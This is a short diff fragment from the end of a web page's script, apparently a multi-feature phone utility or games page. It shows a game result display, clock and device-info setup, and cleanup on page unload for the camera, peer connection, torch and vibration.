+  document.getElementById('gOut').textContent = `Anda: ${p} | AI: ${ai} → ${res}`;
+}
+
+detectDeviceInfo();
+updateClock();
+setInterval(updateClock, 1000);
+renderGamesGrid();
+
+window.addEventListener('beforeunload', () => {
+  stopTorchBlink();
+  stopVoice();
+  stopAllGames();
+  if (conn) conn.close();
+  if (peer) peer.destroy();
+  stopTargetCamera();
+  applyVibrate(false);
+});
+</script>
 </body>
 </html>
